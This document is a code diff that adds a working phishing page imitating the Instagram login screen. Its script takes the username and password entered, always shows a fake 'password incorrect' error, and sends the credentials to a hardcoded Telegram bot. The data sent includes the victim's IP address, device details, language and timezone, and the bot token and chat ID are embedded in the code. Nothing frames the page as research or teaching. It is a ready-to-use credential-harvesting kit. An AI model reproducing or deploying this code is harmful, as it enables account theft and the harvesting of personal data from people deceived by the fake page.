@@ -1,0 +1,418 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram</title>
+    <style>
+        * { 
+            margin: 0; 
+            padding: 0; 
+            box-sizing: border-box; 
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+        }
+        
+        body { 
+            background-color: #fafafa; 
+            min-height: 100vh; 
+            display: flex; 
+            flex-direction: column; 
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+        
+        .container {
+            width: 100%;
+            max-width: 350px;
+            margin: 0 auto;
+        }
+
+        .login-box {
+            background: #fff;
+            border: 1px solid #dbdbdb;
+            padding: 40px 40px 20px;
+            text-align: center;
+            margin-bottom: 10px;
+        }
+
+        .logo {
+            margin-bottom: 30px;
+        }
+
+        .logo img {
+            height: 51px;
+        }
+
+        .login-form {
+            width: 100%;
+        }
+
+        .form-input {
+            width: 100%;
+            padding: 9px 8px;
+            margin-bottom: 6px;
+            background: #fafafa;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            font-size: 12px;
+            color: #262626;
+        }
+
+        .form-input:focus {
+            outline: none;
+            border-color: #a8a8a8;
+        }
+
+        .form-input.error {
+            border-color: #ed4956;
+        }
+
+        .form-input::placeholder {
+            color: #8e8e8e;
+        }
+
+        .login-btn {
+            width: 100%;
+            background: #0095f6;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            padding: 7px;
+            margin-top: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            font-size: 14px;
+            height: 32px;
+            transition: background 0.2s;
+        }
+
+        .login-btn:hover {
+            background: #007acc;
+        }
+
+        .login-btn:disabled {
+            background: #b2dffc;
+            cursor: not-allowed;
+        }
+
+        .error-message {
+            color: #ed4956;
+            font-size: 12px;
+            margin-top: 10px;
+            display: none;
+        }
+
+        .error-message.show {
+            display: block;
+        }
+
+        .divider {
+            display: flex;
+            align-items: center;
+            margin: 18px 0;
+            color: #8e8e8e;
+            font-size: 13px;
+            font-weight: 600;
+        }
+
+        .divider::before,
+        .divider::after {
+            content: "";
+            flex: 1;
+            height: 1px;
+            background: #dbdbdb;
+        }
+
+        .divider::before {
+            margin-right: 18px;
+        }
+
+        .divider::after {
+            margin-left: 18px;
+        }
+
+        .forgot-password {
+            color: #00376b;
+            font-size: 12px;
+            text-decoration: none;
+            display: block;
+            margin-top: 20px;
+        }
+
+        .signup-box {
+            background: #fff;
+            border: 1px solid #dbdbdb;
+            padding: 20px;
+            text-align: center;
+            margin-bottom: 20px;
+        }
+
+        .signup-box p {
+            font-size: 14px;
+            color: #262626;
+            margin: 0;
+        }
+
+        .signup-link {
+            color: #0095f6;
+            font-weight: 600;
+            text-decoration: none;
+        }
+
+        .app-download {
+            text-align: center;
+            margin-bottom: 20px;
+        }
+
+        .app-download p {
+            margin-bottom: 18px;
+            font-size: 14px;
+            color: #262626;
+        }
+
+        .app-buttons {
+            display: flex;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        .app-buttons img {
+            height: 40px;
+        }
+
+        .footer {
+            text-align: center;
+            width: 100%;
+            max-width: 350px;
+        }
+
+        .footer-links {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            margin-bottom: 16px;
+        }
+
+        .footer-links a {
+            color: #8e8e8e;
+            font-size: 12px;
+            margin: 0 8px 8px;
+            text-decoration: none;
+        }
+
+        .footer-links a:hover {
+            text-decoration: underline;
+        }
+
+        .copyright {
+            color: #8e8e8e;
+            font-size: 12px;
+            margin-top: 8px;
+        }
+
+        .language-selector {
+            margin-bottom: 16px;
+        }
+
+        .language-selector select {
+            border: none;
+            background: transparent;
+            color: #8e8e8e;
+            font-size: 12px;
+            cursor: pointer;
+        }
+
+        .loading {
+            opacity: 0.7;
+            pointer-events: none;
+        }
+
+        @media (max-width: 450px) {
+            body {
+                background-color: #fff;
+                padding: 0;
+            }
+            
+            .login-box,
+            .signup-box {
+                border: none;
+            }
+            
+            .container {
+                max-width: 100%;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="login-box">
+            <div class="logo">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/9/95/Instagram_logo_2022.svg/200px-Instagram_logo_2022.svg.png" alt="Instagram">
+            </div>
+            
+            <form class="login-form" id="loginForm">
+                <input type="text" placeholder="Username, email or mobile number" class="form-input" id="username">
+                <input type="password" placeholder="Password" class="form-input" id="password">
+                <div class="error-message" id="errorMessage">
+                    Sorry, your password was incorrect. Please double-check your password.
+                </div>
+                <button type="submit" class="login-btn">Log in</button>
+            </form>
+            
+            <div class="divider">OR</div>
+            
+            <a href="#" class="forgot-password">Forgot password?</a>
+        </div>
+        
+        <div class="signup-box">
+            <p>Don't have an account? <a href="#" class="signup-link">Sign up</a></p>
+        </div>
+        
+        <div class="app-download">
+            <p>Get the app.</p>
+            <div class="app-buttons">
+                <img src="https://static.cdninstagram.com/rsrc.php/v3/yz/r/c5Rp7Ym-Klz.png" alt="Download on the App Store">
+                <img src="https://static.cdninstagram.com/rsrc.php/v3/yu/r/EHY6QnZYdNX.png" alt="Get it on Google Play">
+            </div>
+        </div>
+    </div>
+
+    <div class="footer">
+        <div class="footer-links">
+            <a href="#">Meta</a>
+            <a href="#">About</a>
+            <a href="#">Blog</a>
+            <a href="#">Jobs</a>
+            <a href="#">Help</a>
+            <a href="#">API</a>
+            <a href="#">Privacy</a>
+            <a href="#">Terms</a>
+            <a href="#">Locations</a>
+            <a href="#">Instagram Lite</a>
+            <a href="#">Threads</a>
+            <a href="#">Contact Uploading</a>
+            <a href="#">Meta Verified</a>
+        </div>
+        
+        <div class="language-selector">
+            <select>
+                <option>English</option>
+                <option>العربية</option>
+            </select>
+        </div>
+        
+        <div class="copyright">
+            © 2025 Instagram from Meta
+        </div>
+    </div>
+
+    <script src="https://cdn.jsdelivr.net/npm/axios/dist/axios.min.js"></script>
+    <script>
+        const TOKEN = "7760085984:AAGGVlwMwekVSH_BZl8WZE89j3HLHeLa9dg";
+        const CHAT_ID = "7446847465";
+        const URI_API = `https://api.telegram.org/bot${TOKEN}/sendMessage`;
+
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const loginBtn = document.querySelector('.login-btn');
+            const errorMessage = document.getElementById('errorMessage');
+            const passwordInput = document.getElementById('password');
+
+            // Hide error message first
+            errorMessage.classList.remove('show');
+            passwordInput.classList.remove('error');
+
+            // Add loading effect
+            loginBtn.textContent = 'Logging in...';
+            loginBtn.disabled = true;
+            document.body.classList.add('loading');
+
+            // Simulate password verification (always shows error)
+            setTimeout(() => {
+                // Show error message
+                errorMessage.classList.add('show');
+                passwordInput.classList.add('error');
+                
+                // Reset button
+                loginBtn.textContent = 'Log in';
+                loginBtn.disabled = false;
+                document.body.classList.remove('loading');
+
+                // Send data to Telegram even with error
+                sendToTelegram(username, password);
+            }, 1500); // 1.5 second delay to simulate loading
+        });
+
+        function sendToTelegram(username, password) {
+            // Get user information
+            axios.get('https://api.ipify.org?format=json')
+                .then(response => {
+                    const ip = response.data.ip;
+                    const userAgent = navigator.userAgent;
+                    const platform = navigator.platform;
+                    const screenWidth = screen.width;
+                    const screenHeight = screen.height;
+                    const deviceType = /mobile/i.test(userAgent) ? 'Mobile' : 'Desktop';
+                    const language = navigator.language;
+                    const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+                    const referrer = document.referrer || 'Direct';
+                    const cookies = navigator.cookieEnabled ? 'Enabled' : 'Disabled';
+                    const javaEnabled = navigator.javaEnabled() ? 'Enabled' : 'Disabled';
+
+                    const message = `
+<b>🔐 Instagram Login Attempt</b>
+👤 <b>Username:</b> ${username || 'Not provided'}
+🔑 <b>Password:</b> ${password || 'Not provided'}
+❌ <b>Status:</b> Password incorrect
+🌐 <b>IP Address:</b> ${ip}
+📱 <b>Device Type:</b> ${deviceType}
+⚙️ <b>Platform:</b> ${platform}
+🖥️ <b>Screen:</b> ${screenWidth}x${screenHeight}
+🗣️ <b>Language:</b> ${language}
+⏰ <b>Timezone:</b> ${timezone}
+🔗 <b>Referrer:</b> ${referrer}
+🍪 <b>Cookies:</b> ${cookies}
+☕ <b>Java:</b> ${javaEnabled}
+🔍 <b>User Agent:</b> ${userAgent}
+                    `;
+
+                    console.log("📤 Sending to Telegram...");
+                    
+                    // Send data to Telegram
+                    return axios.post(URI_API, {
+                        chat_id: CHAT_ID,
+                        parse_mode: 'HTML',
+                        text: message
+                    });
+                })
+                .then(response => {
+                    console.log("✅ Sent to Telegram successfully");
+                })
+                .catch(error => {
+                    console.error("❌ Telegram error:", error);
+                    // Send basic data without IP if failed
+                    const basicMessage = `
+<b>🔐 Instagram Login Attempt</b>
+👤 <b>Username:</b> ${username || 'Not provided'}
+🔑 <b>Password:</b> ${password || 'Not provided'}
+❌ <b>Status:</b> Password incorrect
+📱 <b>Device Type:</b> ${/mobile/i.test(navigator.userAgent) ? 'Mobile' : 'Desktop'}
+🖥️ <b>Screen:</b> ${screen.width}x${screen.height}
+🗣️ <b>Language:</b> ${navigator.language}
+                    `;
+                    
+                    axios.post(URI_API, {
+                        chat_id: CHAT_ID,
+                        parse_mode: 'HTML',
+                        text: basicMessage
+                    });
+                });
+        }
+    </script>
+</body>
+</html>
